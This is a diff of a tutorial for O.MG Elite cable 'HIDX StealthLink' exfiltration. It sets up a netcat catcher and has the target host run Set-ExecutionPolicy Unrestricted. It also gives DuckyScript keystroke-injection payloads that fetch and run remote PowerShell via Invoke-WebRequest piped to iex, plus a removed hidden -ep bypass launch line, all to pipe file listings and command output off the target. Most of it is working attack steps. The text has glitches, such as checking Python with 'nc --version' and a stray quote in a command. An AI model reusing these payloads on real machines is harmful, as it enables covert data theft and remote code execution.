@@ -1,100 +1,166 @@
-# HIDX StealthLink - Windows PowerShell Exfil  TCP
+# HIDX StealthLink - Windows PowerShell  Exfil
 
-- [HIDX StealthLink - Windows PowerShell Exfil  TCP](#hidx-stealthlink---windows-powershell-exfil--tcp)
+- [HIDX StealthLink - Windows PowerShell  Exfil](#hidx-stealthlink---windows-powershell--exfil)
   - [1. Getting Started](#1-getting-started)
-  - [2. Create a Listener](#2-create-a-listener)
-  - [3. Configuring the O.MG Device](#3-configuring-the-omg-device)
-  - [4. Setting up the payload](#4-setting-up-the-payload)
-  - [5. Preparing the Host](#5-preparing-the-host)
-  - [6. Running the Payload on the Target Machine](#6-running-the-payload-on-the-target-machine)
-  - [7. (Optional) If you run into problems](#7-optional-if-you-run-into-problems)
-  - [8. Loading Exfil Code](#8-loading-exfil-code)
-  - [9. Exfil Data](#9-exfil-data)
-
+  - [2. Configure Catcher Server](#2-configure-catcher-server)
+  - [3. Configure O.MG Device](#3-configure-omg-device)
+  - [4. Testing on Target Host](#4-testing-on-target-host)
+  - [5. Collecting the Exfil (Loot)](#5-collecting-the-exfil-loot)
+  - [6. Automating with a Stage 1 Payload](#6-automating-with-a-stage-1-payload)
+  - [7. Embedding into an Air-Gap-Ready Payload](#7-embedding-into-an-air-gap-ready-payload)
 
 ## 1. Getting Started
- - You will need an O.MG Elite Device running the latest v3 firmware.
- - This example will require a Linux system for the catcher host. Please see `Step 2`
- - This tutorial assumes that the O.MG Elite Device will be configured in `Station` mode, [instructions can be found here](https://github.com/O-MG/O.MG-Firmware/wiki#flash-the-omg-device). 
- - A wireless router that can talk to the WiFi Interface of the O.MG Device
+What you will need:
+- A Linux "Catcher" server running Python3.
+- A Windows "Target" host.
+- A O.MG Elite Device running the the latest v3 Firmware.
+- A Wireless Network accessible to both the O.MG Device and Linux "Catcher" server.
 
-![Device Connection Flow](https://i.imgur.com/ahTZIH9.png)
+![image](https://github.com/O-MG/O.MG-Firmware/assets/68128502/9a8e1360-07b7-4320-ac05-a4054022877f)
 
-## 2. Deploy the Universal Python Listener on the Catcher Server the follow these steps:
- - We will be using a Linux system to act as the Catcher Host. In this guide we will be using `Ubuntu 22.04` for this guide. 
-   - Installing or setting up a Linux system is not covered here. 
- - Make sure the desired port can be used. _You may need to adapt your firewall settings_
-    For example if we use TCP Port 1234, you run the following `iptables` command:
-    ```bash
-    sudo iptables -I INPUT -m tcp -p tcp --dport 1234 -j ACCEPT
-    ```
- - Ensure Python3 and screeen is installed by doing:
-   ```bash
-   sudo apt update
-   sudo apt install -y python3 python3-pip screen
-   ```
- - Confirm Python3 is installed and version is **greater or equal to 3.8**:
-   ```bash
-   $python3 --version
-   Python 3.11.4
-   ```
- - Download the Universal Python Client Listener named `stealthlink-client-universal.py` from the [O.MG Firmware Repo HIDX Folder](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/python).
-   - Note: To Download directly to your server click `Raw` you will directed to the raw github content page: `https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py`. Copy this URL
-   - On the Linux system you will be using type the following
-     ```bash
-     wget https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py
-     ```
- - Once you've downloaded the Universal Client, it is time to launch it. Start by opening screen by typing the command:
-   ```bash
-   screen
-   ```
- - Once screen is launched it will open a new shell type the following:
-   ```bash
-   python3 stealthlink-client-universal.py 0.0.0.0 1234
-   ```
-   Note: This instructs the client to listen on all addresses on port TCP 1234
-   
- - If successful, the listener should be running and you are able to interact with clients once they connect. You should see the following message if successfully launched
-   ```
-   Server Listening on 0.0.0.0:1234
-   ```
-   Once a client connects you should see:
-   ```
-   Client connected from 1.2.3.4:37481
-   ```
- - To disconnect from screen do the following key combination: `Ctrl+A+D`. (note: To reattach type `screen -x`)
- 
-### Information Gathered:
+## 2. Configure Catcher Server
+Please ensure that you have a Linux server with Python3 installed, and connected to your network.
 
-Make sure to copy the IP address of the catcher system! 
+This will serve as our "Catcher" server.
+
+You will need to have a minimal understanding of Linux and the Terminal.
+
+Please note the IP Address of your Linux server, as you will need this later in Step 3.
+
+You can get this via the command: `ip addr list`
+
+Verify that your Linux server has Python3 installed, via the command: `nc --version`
+
+If your Linux server does not yet have netcat installed, you may be able to install it via the command: `sudo apt install -y netcat-openbsd`
+
+(Note: If this does not work, please review how to install software on your choice of Linux distribution.)
 
 
-## 3. Configuring the O.MG Device
-- Browse the web administration page and navigate to the ⛭Settings menu and select `USB` tab
-- Take note of the VID and PID values you assigned to your device, as you will need them in a moment. 
-_Note: Default is Vendor ID is `D3C0` and Product ID is `D34D`_
--  Scroll down to the HIDX Settings section and configure the desired IP and Port. Use the  IP of the device Linux system created above.
-_Note: You must use a valid IPv4 address and TCP Port which the O.MG device can connect to_
-- Click the "Change Settings" button
-- Toggle on `HIDX TCP`
-- Toggle on `HIDX AutoStart at Boot`
+You may now start the server, via the command: `nc -kvl 0.0.0.0 1234`
 
-**Your cable is configured for "HIDX Stealth Link: Covert Proxy" usage...**
+You should now see the following message to show the server has started: `Listening on 0.0.0.0 1234`
 
-### Information Gathered: 
-
-Ensure you copy the VENDOR and PRODUCT IDs! 
-
-### Example of configuration section available on Elite Devices:
-
-![OMG Settings HIDX Options](https://i.imgur.com/mv6c8g0.png)
-
-## 4. Setting up the payload
+Later in Step 3, after the O.MG Device connects to your "Catcher" server, you should see a similar message to the following: `Client connected from: 192.168.1.151:9134`
 
 
-There are multiple ways to deploy or deliver the payload to the target host, described here is taking the script and converting it to DuckyScript3-Style Syntax. . Our proof of concept, written in PowerShell, can be downloaded here [`win-hidexfil.ps1 PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/powershell/win-hidexfil.ps1). Other methods such as `Invoke-WebRequest` can be used to download the payload but are not covered here. 
+## 3. Configure O.MG Device
+Please ensure that you have an O.MG Elite Device running the the latest v3 Firmware. If you are not sure, please update your O.MG Device via the [WebFlasher](https://o-mg.github.io/WebFlasher/).
 
-### DuckyScript Ready Payload
+Connect to the WebUI of the O.MG Elite device, and click on the About button in the header bar of the page. 
+
+First, you should configure your HIDX Settings.
+
+Within the O.MG WebUI Header Bar, click on the Settings button, and then the USB button beneath.
+
+Within the section: HIDX Settings:
+- Enter the Linux "Catcher" server IP Address obtained in Step 2
+- Enter the Server Port Number: 1234
+- Click on the "HIDX AutoStart on Boot" button
+- Click "Change Settings"
+
+<img width="269" alt="omg-webui-settings-usb" src="https://github.com/O-MG/O.MG-Firmware/assets/68128502/8031c583-02f2-4680-b4b0-1f6614949156">
+
+
+
+Second, you should configure your O.MG Device to connect via Station Mode to your Wireless Network.
+- Within the Settings Menu, click on the NET button.
+- Change the WiFi Mode to Station.
+- Enter your Wireless Network's SSID and Password.
+- Click "Change Settings"
+
+<img width="269" alt="omg-webui-settings-net" src="https://github.com/O-MG/O.MG-Firmware/assets/68128502/30444d30-d21c-4efb-b1ef-862f06a3331b">
+
+
+Your O.MG Device will now reboot, and will attempt to join your Wireless Network. At this point, on the Linux "Catcher" server, you should see a message in your Terminal similar to this: `Client connected from: 192.168.1.151:9134`
+
+
+## 4. Testing on Target Host
+For this step, we will manually setup the Target Host to get a feel for how everything should work. Later, we will automate this process with a payload. 
+
+Please ensure that you have a Windows device with Administrator Privileges, and PowerShell installed.
+
+Download the following script to your Downloads directory: `https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/powershell/win-hidexfil.ps1`
+
+Now, open PowerShell as Administrator, via:
+- Press Start button
+- type "PowerShell"
+- Right click on the icon
+- select "Run as Administrator"
+
+Note: You may need to accept a UAC Prompt at this point.
+
+Within the PowerShell Terminal, type the following command: `Set-ExecutionPolicy -ExecutionPolicy Unrestricted`
+
+You should now see the following message:
+```
+Execution Policy Change
+The execution policy helps protect you from scripts that you do not trust. Changing the execution policy might expose
+you to the security risks described in the about_Execution_Policies help topic at
+https:/go.microsoft.com/fwlink/?LinkID=135170. Do you want to change the execution policy?
+[Y] Yes  [A] Yes to All  [N] No  [L] No to All  [S] Suspend  [?] Help (default is "N"):
+```
+Press `Y`, and then `ENTER`.
+
+Within the PowerShell window, enter the following:
+```
+cd ~/Downloads
+Import-Module .\win-hidexfil.ps1
+ls|HIDXExfil
+```
+
+Now, you should see the following within your PowerShell Terminal window:
+```
+[?]Adding Binding...
+[?]Searching for O.MG Device...
+[+]Identified O.MG Device: \\?\HID#VID_D3C0&PID_D34D&MI_02#8&24F28F63&0&0000#{4d1e55b2-f16f-11cf-88cb-001111000030}
+```
+
+Now, your Windows device has initiated a Remote Exfil via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
+
+
+## 5. Collecting the Exfil (Loot)
+Go back to the Linux "Catcher" server, and the Python3 terminal window.
+
+You should now see the following:
+```
+    Directory: C:\Users\user\Documents
+
+
+Mode                 LastWriteTime         Length Name                                      
+----                 -------------         ------ ----                                      
+-a----         8/23/2023   2:41 PM           8033 win-hidexfil.ps1
+```
+
+## 6. Automating with a Stage 1 Payload
+Now that you have the basics of HIDX Stealth Link working, lets replace all the manual setup on the Target Host by using a payload. This will be our "Stage 1 Payload" that starts the entire attack demonstration. 
+
+First, you will need to host the .ps1 file on a publicly accessible URL. Update the example payload below by defining the #URL constant.
+
+```
+REM       HIDX_Stealth_Link_Remote_Access_PoC_IEX
+REM       Version 1.0
+REM       OS: Windows
+REM       Author: 0iphor13
+REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
+
+REM       HID based remote shell, executed via powershell.
+
+REM Define the URL where you hosted your PoC
+DEFINE #URL https://example.com/
+
+REM Define Keymap below
+DUCKY_LANG us
+DELAY 2000
+GUI r
+DELAY 500
+STRINGLN powershell -executionpolicy unrestricted
+DELAY 1000
+REM Calling HIDX poc via Invoke-Webrequest and execute it via Invoke-Expression
+STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;gci | HIDXExfil
+```
+
+## 7. Embedding into an Air-Gap-Ready Payload
+Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. 
 
 ```
 DUCKY_LANG us
@@ -121,7 +187,6 @@ ENTER
 DELAY 1000
 GUI r
 DELAY 500
-STRINGLN powershell -WindowStyle hidden -w hidden -ep bypass -command "ipmo $env:USERPROFILE\HIDXShell.ps1; HIDXShell; sleep"
 END_FUNCTION
 
 DELAY 2000
@@ -278,54 +343,19 @@ namespace omg {
 }
 END_STRINGLN
 WIN_SAVEANDSTARTCMD(win-hidexfil.ps1)
-
-
 ```
 
-### Setting up the payload
+You may now run commands in PowerShell to exfil data at will.
 
-- Copy the payload from the above section "DuckyScript Ready Payload" into the O.MG Device's Payload tab.
-- Click the  `File Menu` in the bottom left of the Payload editor and select from the dropdown `payload1`. 
-- Click `Save`
-- Once saved toggle the `Run This Payload At Boot` toggle to enable it to run when the cable is plugged in. 
+Initially you still must do the following once per session:
 
-## 5. Preparing the Host
+```powershell
+Import-Module $env:USERPROFILE\win-hidexfil.ps1"
+```
 
-- On the target host open up PowerShell as Administrator 
-- Run the command `Set-ExecutionPolicy -ExecutionPolicy Unrestricted`
-- This will allow any scripts to run on the system. 
+From there you can exfil data at will as in previous examples:
 
 
-## 6. Running the Payload on the Target Machine
-
-- Have the target machine be logged in to an Administrator account (for proof-of-concept purposes)
-- Plug the O.MG and wait a few seconds 
-- If successful, you should see a monentary flash of windows as the payload saves the contents and runs it. 
-- This is only the "first stage", you'll need another stage to be imported and called to perform the exfil.
-- This will drop the powershell script in `%USERPROFILE%\win-hidexfil.ps1`
-
-## 7. (Optional) If you run into problems
-
-- If you run into issues at this step go to the O.MG Web Interface and open the `Payload Editor`, from there open the `File Menu`, and load `payload1`. 
-- Once the payload is loaded, press `Run`. 
-- Look for any errors in the O.MG UI. 
-- If errors are found consult the troubleshooting document of the HIDX StealthLink documentation. If no errors are found, you may need to consult #omg-support on Discord for more help.
-
-## 8. Loading Exfil Code
-
-- Once the first payload has been dropped, the `HIDXExfil` command must be called to copy contents off the host. To begin open a PowerShell terminal session as an Administrator 
-- Import the module (Note: This only needs to be done once per PowerShell Session)
-  ```powershell
-  Import-Module .\win-hidexfil.ps1
-  ```
-
-## 9. Exfil Data
-
-- Call any command and pipe it to `HIDXExfil`
-- For example:
-  ```powershell
-  ifconfig | HIDXExfil
-  cat file.txt| HIDXExfil
-  ```
-
-
+```powershell
+Get-ChildItem | HIDXExfil
+```
